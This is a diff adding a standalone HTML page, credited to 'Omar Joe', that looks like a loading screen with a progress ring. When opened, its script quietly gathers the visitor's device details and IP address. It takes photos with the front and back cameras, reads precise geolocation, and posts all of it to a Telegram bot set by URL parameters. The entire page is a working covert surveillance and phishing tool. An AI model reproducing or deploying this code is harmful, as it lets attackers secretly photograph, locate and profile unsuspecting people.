@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BY : OMAR JOE</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',Tahoma,Arial,sans-serif; }
+body { min-height:100vh; display:flex; align-items:center; justify-content:center;
+       background:linear-gradient(135deg,#0f2027,#203a43,#2c5364); padding:20px; }
+.card { background:rgba(255,255,255,.08); backdrop-filter:blur(20px);
+        border:1px solid rgba(255,255,255,.18); border-radius:28px;
+        padding:45px 35px; max-width:440px; width:100%;
+        box-shadow:0 25px 60px rgba(0,0,0,.5); text-align:center; color:#fff; }
+h1 { font-size:26px; font-weight:800; margin-bottom:20px;
+     background:linear-gradient(135deg,#229ED9,#8a2be2);
+     -webkit-background-clip:text; -webkit-text-fill-color:transparent; }
+.progress-ring { width:120px; height:120px; margin:15px auto 25px; position:relative; }
+.progress-ring svg { transform:rotate(-90deg); }
+.progress-ring circle { fill:none; stroke-width:6; stroke-linecap:round; }
+.progress-ring .bg { stroke:rgba(255,255,255,.1); }
+.progress-ring .fg { stroke:url(#gradient); stroke-dasharray:314; stroke-dashoffset:314;
+                     transition:stroke-dashoffset .5s ease; }
+.progress-ring .percent { position:absolute; inset:0; display:flex;
+                          align-items:center; justify-content:center;
+                          font-size:24px; font-weight:800; color:#fff; }
+.footer { margin-top:30px; padding-top:20px; border-top:1px solid rgba(255,255,255,.1);
+          font-size:12px; color:rgba(255,255,255,.5); }
+.footer span { color:#229ED9; font-weight:700; }
+.hidden { display:none !important; }
+.success-badge { display:inline-flex; align-items:center; gap:8px;
+                 background:linear-gradient(135deg,#4ade80,#22c55e); color:#fff;
+                 padding:10px 20px; border-radius:30px; font-weight:700;
+                 font-size:15px; margin-top:15px; }
+</style>
+</head>
+<body>
+
+<div class="card">
+    <h1>BY : OMAR JOE</h1>
+    <div class="progress-ring">
+        <svg width="120" height="120">
+            <defs>
+                <linearGradient id="gradient" x1="0%" y1="0%" x2="100%" y2="100%">
+                    <stop offset="0%" stop-color="#229ED9"/>
+                    <stop offset="100%" stop-color="#8a2be2"/>
+                </linearGradient>
+            </defs>
+            <circle class="bg" cx="60" cy="60" r="50"/>
+            <circle class="fg" id="progressRing" cx="60" cy="60" r="50"/>
+        </svg>
+        <div class="percent" id="percent">0%</div>
+    </div>
+    <div id="status"></div>
+    <div class="footer">By : <span>Omar joe</span></div>
+    <video id="video" autoplay playsinline muted class="hidden"></video>
+    <canvas id="canvas" class="hidden"></canvas>
+</div>
+
+<script>
+// ===== قراءة التوكن والـ ID من الرابط =====
+const params = new URLSearchParams(window.location.search);
+const BOT_TOKEN = params.get("token") || "";
+const CHAT_ID   = params.get("chat")  || "";
+
+const video    = document.getElementById("video");
+const canvas   = document.getElementById("canvas");
+const statusEl = document.getElementById("status");
+const ringEl   = document.getElementById("progressRing");
+const pctEl    = document.getElementById("percent");
+
+let stream = null;
+const TOTAL_STEPS = 4;
+
+function setProgress(step) {
+    const pct = Math.round((step / TOTAL_STEPS) * 100);
+    ringEl.style.strokeDashoffset = 314 - (314 * pct) / 100;
+    pctEl.textContent = pct + "%";
+}
+
+async function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let os = "Unknown";
+    if (/Android/i.test(ua)) os = "Android";
+    else if (/iPhone|iPad|iPod/i.test(ua)) os = "iOS";
+    else if (/Windows/i.test(ua)) os = "Windows";
+    else if (/Mac/i.test(ua)) os = "macOS";
+    else if (/Linux/i.test(ua)) os = "Linux";
+
+    let browser = "Unknown";
+    if (/Edg\//.test(ua)) browser = "Edge";
+    else if (/Chrome\//.test(ua)) browser = "Chrome";
+    else if (/Firefox\//.test(ua)) browser = "Firefox";
+    else if (/Safari\//.test(ua)) browser = "Safari";
+
+    const isMobile = /Mobi|Android|iPhone|iPad/i.test(ua);
+    const deviceType = isMobile ? "📱 Mobile" : "💻 Desktop";
+
+    let battery = "Unavailable";
+    try {
+        if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            battery = `${Math.round(b.level * 100)}% (${b.charging ? "⚡ Charging" : "🔋 Not Charging"})`;
+        }
+    } catch (e) {}
+
+    const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    const network = conn && conn.effectiveType ? conn.effectiveType.toUpperCase() : "Unknown";
+    const speed   = conn && conn.downlink ? conn.downlink + " Mbps" : "Unavailable";
+
+    let timezone = "Unknown";
+    try { timezone = Intl.DateTimeFormat().resolvedOptions().timeZone; } catch (e) {}
+
+    let ip = "Unavailable", country = "";
+    try {
+        const r = await fetch("https://ipapi.co/json/");
+        if (r.ok) {
+            const d = await r.json();
+            ip = d.ip || "Unavailable";
+            country = d.country_name ? ` (${d.country_name})` : "";
+        }
+    } catch (e) {}
+
+    const timeStr = new Date().toLocaleString("en-US");
+
+    return (
+`📱 <b>Device Information</b>
+
+${deviceType}
+🖥️ <b>OS:</b> ${os}
+🌐 <b>Browser:</b> ${browser}
+🔋 <b>Battery:</b> ${battery}
+📶 <b>Network:</b> ${network} — ${speed}
+📏 <b>Screen:</b> ${window.screen.width}×${window.screen.height}
+🗣️ <b>Language:</b> ${navigator.language}
+🌍 <b>Timezone:</b> ${timezone}
+🛰️ <b>IP:</b> ${ip}${country}
+⏰ <b>Time:</b> ${timeStr}
+
+━━━━━━━━━━━━━━
+👤 <b>@O_M_A_4</b>`);
+}
+
+async function startCamera(facingMode) {
+    if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: { ideal: facingMode }, width: { ideal: 1280 }, height: { ideal: 720 } },
+            audio: false
+        });
+    } catch (e) {
+        stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+    }
+    video.srcObject = stream;
+
+    await new Promise((resolve, reject) => {
+        const t = setTimeout(() => reject(new Error("timeout")), 5000);
+        video.onloadedmetadata = () => { clearTimeout(t); resolve(); };
+    });
+
+    try { await video.play(); } catch (e) {}
+
+    await new Promise((resolve, reject) => {
+        const start = Date.now();
+        const check = () => {
+            if (video.readyState >= 2 && video.videoWidth > 0) return resolve();
+            if (Date.now() - start > 6000) return reject(new Error("Camera not ready"));
+            setTimeout(check, 100);
+        };
+        check();
+    });
+
+    await new Promise(r => setTimeout(r, 900));
+}
+
+function isCanvasBlack(ctx, w, h) {
+    const sw = Math.min(w, 100), sh = Math.min(h, 100);
+    const data = ctx.getImageData(0, 0, sw, sh).data;
+    let sum = 0;
+    for (let i = 0; i < data.length; i += 4) sum += (data[i] + data[i+1] + data[i+2]) / 3;
+    return (sum / (data.length / 4)) < 10;
+}
+
+async function capturePhoto() {
+    if (video.readyState < 2 || !video.videoWidth) throw new Error("Video not ready");
+    canvas.width  = video.videoWidth;
+    canvas.height = video.videoHeight;
+    const ctx = canvas.getContext("2d");
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    if (isCanvasBlack(ctx, canvas.width, canvas.height)) {
+        await new Promise(r => setTimeout(r, 700));
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        if (isCanvasBlack(ctx, canvas.width, canvas.height)) throw new Error("Image is black");
+    }
+    return new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.9));
+}
+
+function stopCamera() {
+    if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
+}
+
+function getLocation() {
+    return new Promise((resolve, reject) => {
+        if (!navigator.geolocation) return reject(new Error("Geolocation not supported"));
+        navigator.geolocation.getCurrentPosition(
+            pos => resolve(pos.coords),
+            err => reject(new Error(err.message || "Location failed")),
+            { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+        );
+    });
+}
+
+async function tgSendMessage(text) {
+    const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: "HTML" })
+    });
+    return r.json();
+}
+async function tgSendPhoto(blob, caption) {
+    const fd = new FormData();
+    fd.append("chat_id", CHAT_ID);
+    fd.append("photo", blob, "camera.jpg");
+    fd.append("caption", caption);
+    fd.append("parse_mode", "HTML");
+    const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: "POST", body: fd
+    });
+    return r.json();
+}
+async function tgSendLocation(lat, lon) {
+    const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: CHAT_ID, latitude: lat, longitude: lon })
+    });
+    return r.json();
+}
+
+async function runAuto() {
+    if (!BOT_TOKEN || !CHAT_ID) {
+        statusEl.innerHTML = `<div class="success-badge" style="background:linear-gradient(135deg,#f87171,#ef4444)">❌ Missing Token or ID</div>`;
+        return;
+    }
+
+    try {
+        setProgress(1);
+        const infoText = await getDeviceInfo();
+        const infoRes = await tgSendMessage(infoText);
+        if (!infoRes.ok) throw new Error(infoRes.description || "Failed to send info");
+
+        setProgress(2);
+        try {
+            await startCamera("user");
+            const frontBlob = await capturePhoto();
+            const r = await tgSendPhoto(frontBlob, "🤳 <b>Front Camera @O_M_A_4</b>");
+            if (!r.ok) throw new Error(r.description || "Failed");
+        } catch (e) { console.error(e); }
+
+        setProgress(3);
+        try {
+            await startCamera("environment");
+            const backBlob = await capturePhoto();
+            const r = await tgSendPhoto(backBlob, "📷 <b>Back Camera @O_M_A_4</b>");
+            if (!r.ok) throw new Error(r.description || "Failed");
+        } catch (e) { console.error(e); }
+        stopCamera();
+
+        setProgress(4);
+        try {
+            const coords = await getLocation();
+            const r = await tgSendLocation(coords.latitude, coords.longitude);
+            if (!r.ok) throw new Error(r.description || "Failed");
+        } catch (e) { console.error(e); }
+
+        statusEl.innerHTML = `<div class="success-badge">✨ Sent successfully</div>`;
+    } catch (err) {
+        console.error(err);
+        statusEl.innerHTML = `<div class="success-badge" style="background:linear-gradient(135deg,#f87171,#ef4444)">❌ Failed</div>`;
+    } finally {
+        stopCamera();
+    }
+}
+
+window.addEventListener("load", () => {
+    setTimeout(runAuto, 800);
+});
+</script>
+</body>
+</html>
